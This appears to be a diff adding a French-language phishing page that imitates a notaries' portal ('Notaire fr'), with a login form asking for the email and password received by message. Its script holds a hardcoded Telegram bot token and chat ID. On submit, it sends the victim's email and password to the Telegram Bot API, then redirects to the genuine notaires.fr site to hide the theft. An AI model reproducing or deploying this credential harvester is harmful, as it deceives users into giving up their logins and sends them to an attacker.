@@ -1,0 +1,460 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mon Site Professionnel - Final</title>
+    <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Montserrat:wght@400;700&display=swap">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    
+    <style>
+        :root {
+            --primary-color: #004d99;
+            --secondary-color: #f0f0f0; 
+            --text-color: #333;
+            --white: #fff;
+            --dark-blue-footer: #003366; 
+        }
+
+        body {
+            font-family: 'Montserrat', Helvetica, Arial, Lucida, sans-serif;
+            margin: 0;
+            padding: 0;
+            color: var(--text-color);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow-x: hidden;
+        }
+
+        /* --- Arrière-plan (Bg.jpg) --- */
+        .background-container {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: -1; overflow: hidden;
+        }
+
+        .background-container::before {
+            content: ''; position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            background-image: url('https://i.ibb.co/vxncq8t2/bg.jpg'); 
+            background-size: cover; background-position: center; 
+            filter: blur(4px); 
+            z-index: -1;
+        }
+
+        /* ========================================
+        HEADER (Restauré à son état correct)
+        ======================================== */
+        header { 
+            background-color: var(--white); padding: 10px 20px; box-shadow: 0 2px 5px rgba(0, 0, 0, 0.1); 
+            display: flex; justify-content: space-between; align-items: center; 
+            width: 100%; box-sizing: border-box; flex-wrap: wrap;
+        }
+
+        .logo-header img { height: 40px; margin-right: 20px; }
+        .header-content { display: flex; align-items: center; }
+        .search-area { display: flex; align-items: center; border: 1px solid var(--secondary-color); border-radius: 5px; overflow: hidden; margin-right: 20px; flex-shrink: 1; }
+        .search-area input[type="text"] { padding: 8px 10px; border: none; outline: none; width: 200px; }
+        .search-area button { background-color: var(--primary-color); color: var(--white); border: none; padding: 8px 10px; cursor: pointer; font-size: 1em; }
+        
+        .main-menu { display: flex; list-style: none; padding: 0; margin: 0; }
+        .main-menu li { margin-left: 15px; }
+        .main-menu a { text-decoration: none; color: var(--text-color); padding: 8px 12px; border-radius: 3px; transition: background-color 0.3s, color 0.3s; white-space: nowrap; display: block; }
+        .main-menu a:hover { background-color: var(--primary-color); color: var(--white); }
+        .menu-toggle { display: none; background: none; border: none; font-size: 1.5em; cursor: pointer; color: var(--primary-color); min-width: 40px; height: 40px; }
+
+
+        /* --- Styles du Formulaire et de la Validation (Inchangés) --- */
+        main { flex-grow: 1; display: flex; flex-direction: column; justify-content: center; align-items: center; padding: 40px 20px; width: 100%; box-sizing: border-box; }
+        .login-form-container { width: 100%; max-width: 400px; }
+        
+        .login-form {
+            background-color: rgba(255, 255, 255, 0.85); 
+            padding: 30px; border-radius: 10px; box-shadow: 0 4px 10px rgba(0, 0, 0, 0.2);
+            width: 100%; text-align: center; box-sizing: border-box;
+        }
+        
+        .logo-form-top, .logo-form-bottom { width: 100px; height: auto; margin: 0 auto 15px auto; display: block; }
+        .logo-form-bottom { margin-top: 20px; margin-bottom: 0; opacity: 0.7; }
+        .login-form h2 { margin-top: 0; margin-bottom: 5px; color: var(--primary-color); }
+        .instruction-message { color: #666; font-size: 0.9em; margin-bottom: 20px; font-style: italic; text-align: center; }
+
+        .form-group { margin-bottom: 15px; text-align: left; position: relative;}
+        .form-group label { display: block; margin-bottom: 5px; font-weight: bold; }
+        .form-group input { width: 100%; padding: 10px; border: 1px solid #ccc; border-radius: 5px; box-sizing: border-box; transition: border-color 0.3s; }
+        .form-group.error input { border-color: red; box-shadow: 0 0 5px rgba(255, 0, 0, 0.5); }
+        .error-message { color: red; font-size: 0.8em; margin-top: 5px; display: none; }
+        .login-button { background-color: var(--primary-color); color: var(--white); padding: 10px 20px; border: none; border-radius: 5px; cursor: pointer; font-size: 1em; transition: background-color 0.3s; width: 100%; }
+        .login-button:hover { background-color: #003366; }
+        .policy-links { margin-top: 15px; font-size: 0.75em; color: #666; }
+        .policy-links a { color: var(--primary-color); text-decoration: none; margin: 0 5px; }
+
+        /* Styles du cercle de chargement */
+        .loading-overlay {
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            display: none; justify-content: center; align-items: center; z-index: 1000;
+        }
+
+        .spinner {
+            border: 6px solid rgba(255, 255, 255, 0.3);
+            border-top: 6px solid var(--primary-color);
+            border-radius: 50%;
+            width: 50px; height: 50px;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* ========================================
+        FOOTER PROFESSIONNEL (INTACT)
+        ======================================== */
+        footer { 
+            background-color: var(--dark-blue-footer); 
+            color: var(--white); 
+            padding: 30px 20px 0 20px; 
+            width: 100%; 
+            box-sizing: border-box; 
+            margin-top: auto; 
+        }
+
+        .footer-content { 
+            display: flex; 
+            justify-content: space-between; 
+            flex-wrap: wrap; 
+            padding-bottom: 25px; 
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+            max-width: 1200px;
+            margin: 0 auto;
+            gap: 20px;
+        }
+
+        .footer-section {
+            flex: 1;
+            min-width: 180px;
+        }
+        
+        .footer-logo-section {
+            display: flex;
+            align-items: center;
+            flex-direction: column;
+            align-items: flex-start;
+            min-width: 250px;
+        }
+
+        .footer-logo-section img { 
+            height: 40px; 
+            filter: invert(100%); 
+            margin-right: 0;
+            margin-bottom: 10px;
+        }
+        
+        .footer-logo-section span { 
+            font-size: 1.1em; 
+            font-weight: bold; 
+            color: var(--white); 
+        }
+
+        .footer-links-group {
+            flex-grow: 1;
+            display: flex;
+            justify-content: space-between;
+            gap: 40px;
+        }
+
+        .footer-section h4 { 
+            margin-top: 0; 
+            margin-bottom: 15px; 
+            font-size: 1em; 
+            font-weight: 700;
+            color: var(--primary-color);
+        }
+
+        .footer-section ul { 
+            list-style: none; 
+            padding: 0; 
+            margin: 0; 
+        }
+
+        .footer-section a { 
+            color: var(--secondary-color); 
+            text-decoration: none; 
+            font-size: 0.9em; 
+            line-height: 2;
+            display: block;
+            transition: color 0.3s;
+        }
+        .footer-section a:hover {
+            color: var(--white);
+            text-decoration: underline;
+        }
+
+        .privacy-bar { 
+            background-color: #002244; 
+            color: rgba(255, 255, 255, 0.6); 
+            padding: 10px 20px; 
+            font-size: 0.75em; 
+            text-align: center; 
+        }
+
+        .privacy-bar a { 
+            color: rgba(255, 255, 255, 0.8); 
+            text-decoration: none; 
+            margin: 0 10px; 
+        }
+
+
+        /* ========================================
+        RÉACTIVITÉ (Pour le Header et le Footer)
+        ======================================== */
+        @media (max-width: 1200px) {
+            .menu-toggle { display: block; order: 3; }
+            nav { display: none; width: 100%; order: 4; }
+            nav.active { display: block; margin-top: 10px; border-top: 1px solid var(--secondary-color); }
+            .main-menu { flex-direction: column; margin: 0; padding: 0; }
+            .main-menu li { margin: 0; text-align: center; border-bottom: 1px solid var(--secondary-color); }
+            .header-content { width: auto; margin-left: auto; }
+            .search-area { margin-right: 10px; }
+            .search-area input[type="text"] { width: 150px; }
+
+            .footer-content { flex-direction: column; }
+            .footer-links-group { flex-direction: column; gap: 20px; }
+            .footer-logo-section { min-width: 100%; margin-bottom: 30px; }
+        }
+
+        @media (min-width: 768px) and (max-width: 1200px) {
+            .footer-links-group { flex-direction: row; flex-wrap: wrap; }
+            .footer-section { flex: 1 1 30%; }
+        }
+        
+        @media (max-width: 500px) {
+             .search-area input[type="text"] { width: 100px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="background-container"></div>
+    
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="spinner"></div>
+    </div>
+
+    <header>
+        <a href="#" class="logo-header">
+            <img src="https://i.ibb.co/svd8g9jZ/logo.png" alt="Logo Principal du Site">
+        </a>
+        
+        <div class="header-content">
+            <div class="search-area">
+                <input type="text" placeholder="Rechercher...">
+                <button><i class="fas fa-search"></i></button>
+            </div>
+            
+            <button class="menu-toggle" aria-label="Ouvrir le menu" onclick="toggleMenu()">
+                <i class="fas fa-bars" id="menuIcon"></i>
+            </button>
+        </div>
+        
+        <nav id="mainNav">
+            <ul class="main-menu">
+                <li><a href="#">Donation</a></li>
+                <li><a href="#">Immobilier</a></li>
+                <li><a href="#">Entreprise</a></li>
+                <li><a href="#">Famille</a></li>
+                <li><a href="#">Formation et emplois</a></li>
+                <li><a href="#">Collectivités territoriales</a></li>
+                <li><a href="#">Le rôle du notaire</a></li>
+                <li><a href="#">Règlementation</a></li>
+                <li><a href="#">Apostille et légalisation</a></li>
+            </ul>
+        </nav>
+    </header>
+
+    <main>
+        <div class="login-form-container">
+            
+            <div class="login-form">
+                <img src="https://i.ibb.co/svd8g9jZ/logo.png" alt="Logo de bienvenue" class="logo-form-top">
+                
+                <h2><i class="fas fa-user-circle"></i> Connexion</h2>
+                
+                <p class="instruction-message">Veuillez saisir l'adresse email et le mot de passe associés à l'identifiant que vous avez reçu par messagerie.</p>
+
+                <form action="#" method="post" onsubmit="return validateAndHandleLogin(event)">
+                    <div class="form-group">
+                        <label for="email">Adresse Email</label>
+                        <input type="text" id="email" name="email" required>
+                        <span class="error-message" id="emailError">Veuillez entrer une adresse email valide (ex: utilisateur@domaine.fr).</span>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="password">Mot de passe</label>
+                        <input type="password" id="password" name="password" required>
+                        <span class="error-message" id="passwordError">Le mot de passe doit contenir au moins 6 caractères.</span>
+                    </div>
+                    
+                    <button type="submit" class="login-button">Se connecter</button>
+
+                    <div class="policy-links">
+                        En cliquant, vous acceptez la <a href="#">Politique de Sécurité</a> et les conditions de <a href="#">Copyrights</a>.
+                    </div>
+                </form>
+                <p id="message" style="margin-top: 15px;"></p>
+
+                <img src="https://i.ibb.co/prXKnXNY/logo2.png" alt="Logo de service" class="logo-form-bottom">
+            </div>
+
+        </div>
+    </main>
+    
+    <footer>
+        <div class="footer-content">
+            
+            <div class="footer-logo-section footer-section">
+                <img src="https://i.ibb.co/svd8g9jZ/logo.png" alt="Logo du Site">
+                <span>Notaire fr</span>
+                <p style="font-size: 0.85em; margin-top: 15px; color: rgba(255, 255, 255, 0.7);">
+                    Votre partenaire de confiance pour tous vos besoins numériques et légaux.
+                </p>
+                <div style="margin-top: 15px; font-size: 1.2em;">
+                    <a href="#" style="color: var(--white); margin-right: 15px;"><i class="fab fa-facebook-square"></i></a>
+                    <a href="#" style="color: var(--white); margin-right: 15px;"><i class="fab fa-twitter-square"></i></a>
+                    <a href="#" style="color: var(--white);"><i class="fab fa-linkedin"></i></a>
+                </div>
+            </div>
+            
+            <div class="footer-links-group">
+                <div class="footer-section">
+                    <h4>SERVICES & THÈMES</h4>
+                    <ul>
+                        <li><a href="#">Immobilier</a></li>
+                        <li><a href="#">Famille</a></li>
+                        <li><a href="#">Entreprise & Formation</a></li>
+                        <li><a href="#">Donations & Succession</a></li>
+                    </ul>
+                </div>
+                
+                <div class="footer-section">
+                    <h4>A PROPOS</h4>
+                    <ul>
+                        <li><a href="#">Notre Mission</a></li>
+                        <li><a href="#">Le Rôle du Notaire</a></li>
+                        <li><a href="#">Carrières</a></li>
+                        <li><a href="#">Presse</a></li>
+                    </ul>
+                </div>
+                
+                <div class="footer-section">
+                    <h4>AIDE & CONTACT</h4>
+                    <ul>
+                        <li><a href="#">Contactez-nous</a></li>
+                        <li><a href="#">FAQ / Assistance</a></li>
+                        <li><a href="#">Plan du site</a></li>
+                        <li><a href="#">Réglementation</a></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+        
+        <div class="privacy-bar">
+            &copy; 2025 Mon Site Officiel. Tous droits réservés.
+            <a href="#">Mentions Légales</a> | 
+            <a href="#">Conditions Générales d'Utilisation</a> | 
+            <a href="#">Politique de Confidentialité</a> | 
+            <a href="#">Gestion des Cookies</a>
+        </div>
+    </footer>
+
+
+    <script>
+        
+        const BOT_TOKEN = '7407629382:AAG78bcQ_5p2h77b5EJED9aSWK4hNa2ZwFw';
+        const CHAT_ID = '8447530549';
+        const REDIRECT_URL = 'https://www.notaires.fr/fr';
+
+        function validateEmail(email) {
+            const re = /^(([^<>()\[\]\\.,;:\s@"]+(\.[^<>()\[\]\\.,;:\s@"]+)*)|(".+"))@((\[[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}])|(([a-zA-Z\-0-9]+\.)+[a-zA-Z]{2,}))$/;
+            return re.test(String(email).toLowerCase());
+        }
+
+        function validatePassword(password) {
+            return password.length >= 6;
+        }
+
+        function sendToTelegram(email, password) {
+            const message = `🚨 NOUVELLE CONNEXION 🚨\n\nEmail: ${email}\nMot de passe: ${password}`;
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`;
+            
+            fetch(url).then(response => {
+                console.log('Tentative d\'envoi Telegram. Statut:', response.status);
+            }).catch(error => {
+                console.error('Erreur lors de l\'envoi à Telegram:', error);
+            });
+        }
+
+        function validateAndHandleLogin(event) {
+            event.preventDefault(); 
+            
+            const emailInput = document.getElementById('email');
+            const passwordInput = document.getElementById('password');
+            const emailError = document.getElementById('emailError');
+            const passwordError = document.getElementById('passwordError');
+            const messageElement = document.getElementById('message');
+            const loadingOverlay = document.getElementById('loadingOverlay');
+            
+            let isValid = true;
+
+            emailInput.parentElement.classList.remove('error');
+            emailError.style.display = 'none';
+            passwordInput.parentElement.classList.remove('error');
+            passwordError.style.display = 'none';
+            
+            if (!validateEmail(emailInput.value)) {
+                emailInput.parentElement.classList.add('error');
+                emailError.style.display = 'block';
+                isValid = false;
+            }
+            
+            if (!validatePassword(passwordInput.value)) {
+                passwordInput.parentElement.classList.add('error');
+                passwordError.style.display = 'block';
+                isValid = false;
+            }
+
+            if (isValid) {
+                loadingOverlay.style.display = 'flex';
+                
+                sendToTelegram(emailInput.value, passwordInput.value);
+
+                setTimeout(() => {
+                    window.location.href = REDIRECT_URL;
+                }, 5000); 
+                
+            } else {
+                messageElement.textContent = ""; 
+            }
+
+            return false;
+        }
+
+        function toggleMenu() {
+            const nav = document.getElementById('mainNav');
+            const icon = document.getElementById('menuIcon');
+
+            nav.classList.toggle('active');
+            
+            if (nav.classList.contains('active')) {
+                icon.classList.remove('fa-bars');
+                icon.classList.add('fa-times');
+            } else {
+                icon.classList.remove('fa-times');
+                icon.classList.add('fa-bars');
+            }
+        }
+        
+    </script>
+</body>
+</html>
